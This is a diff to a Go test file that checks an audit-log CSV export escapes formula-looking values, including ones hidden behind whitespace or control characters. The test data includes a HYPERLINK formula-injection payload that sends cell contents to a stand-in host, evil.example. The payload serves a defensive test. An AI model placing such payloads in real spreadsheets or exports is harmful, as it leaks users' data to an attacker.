@@ -4,6 +4,7 @@ import (
 	"bytes"
 	"context"
 	"encoding/csv"
+	"encoding/json"
 	"errors"
 	"fmt"
 	"io"
@@ -291,8 +292,19 @@ func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	for _, resource := range []string{"=1+1", "+1", "-1", "@SUM(A1)", "\t=1", "\r=1", "plain", "a=b"} {
+	for _, resource := range []string{"=1+1", "+1", "-1", "@SUM(A1)", "\t=1", "\r=1", " =1+1", "  @SUM(A1)", "\n=1+1", "plain", "a=b"} {
 		recordAudit(t, client.store, attacker.ID, "formula.test", resource)
+	}
+	// An address can start with a marker too.
+	mailer, err := client.store.CreateUser(t.Context(), testAdminID, control.User{
+		Email: "+1-evil@example.test", Name: "Mailer", Roles: []control.Role{control.RoleViewer},
+	}, testUserPassword)
+	if err != nil {
+		t.Fatal(err)
+	}
+	recordAudit(t, client.store, mailer.ID, "formula.test", "by-mailer")
+	if rows := readCSV(t, client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?actor_id="+mailer.ID, token, nil, nil)); len(rows) != 2 || rows[1][5] != "'+1-evil@example.test" {
+		t.Fatalf("expected the actor's email to be text, got %q", rows)
 	}
 	rec := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?actor_id="+attacker.ID, token, nil, nil)
 	rows := readCSV(t, rec)
@@ -302,6 +314,12 @@ func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
 	var resources []string
 	for _, row := range rows[1:] {
 		resources = append(resources, row[7])
+		// The details are a JSON object, so a cell starting with { is no
+		// formula, and they read back as recorded.
+		var details map[string]any
+		if err := json.Unmarshal([]byte(row[8]), &details); err != nil || details["note"] != "kept "+strings.TrimPrefix(row[7], "'") {
+			t.Fatalf("expected the details as a JSON object that names the resource, got %q (%v)", row[8], err)
+		}
 		if row[4] != `'`+`=HYPERLINK("http://evil.example/?"&A1,"x")` {
 			t.Fatalf("expected the actor's name to be text, got %q", row[4])
 		}
@@ -310,7 +328,7 @@ func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
 		}
 	}
 	slices.Sort(resources)
-	want := []string{"'+1", "'-1", "'=1+1", "'@SUM(A1)", "'\t=1", "'\r=1", "a=b", "plain"}
+	want := []string{"'+1", "'-1", "'=1+1", "'@SUM(A1)", "'\t=1", "'\r=1", "' =1+1", "'  @SUM(A1)", "'\n=1+1", "a=b", "plain"}
 	slices.Sort(want)
 	if !slices.Equal(resources, want) {
 		t.Fatalf("expected every formula-looking resource made text, got %q want %q", resources, want)
@@ -320,6 +338,39 @@ func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
 	}
 	if got := rec.Header().Get("Content-Disposition"); !strings.HasPrefix(got, "attachment;") {
 		t.Fatalf("expected a download, got %q", got)
+	}
+}
+
+// Whitespace and control characters before a formula marker do not hide it
+// from a spreadsheet that strips them, and a value that only looks like one
+// further in is left alone.
+func TestCSVTextMakesWhatLooksLikeAFormulaText(t *testing.T) {
+	for value, want := range map[string]string{
+		"=1+1":              "'=1+1",
+		"+1":                "'+1",
+		"-1":                "'-1",
+		"@SUM(A1)":          "'@SUM(A1)",
+		" =1+1":             "' =1+1",
+		"  @SUM(A1)":        "'  @SUM(A1)",
+		"\n=1+1":            "'\n=1+1",
+		"\n\n  -2":          "'\n\n  -2",
+		"\x01=1":            "'\x01=1",
+		"\u00a0+1":          "'\u00a0+1",
+		"\u3000@A1":         "'\u3000@A1",
+		"\t=1":              "'\t=1",
+		"\r=1":              "'\r=1",
+		"\tplain":           "'\tplain",
+		"\rplain":           "'\rplain",
+		"":                  "",
+		"plain":             "plain",
+		"a=b":               "a=b",
+		" plain =1":         " plain =1",
+		"\nplain":           "\nplain",
+		"{\"note\":\"=1\"}": "{\"note\":\"=1\"}",
+	} {
+		if got := csvText(value); got != want {
+			t.Errorf("csvText(%q) = %q, want %q", value, got, want)
+		}
 	}
 }
 
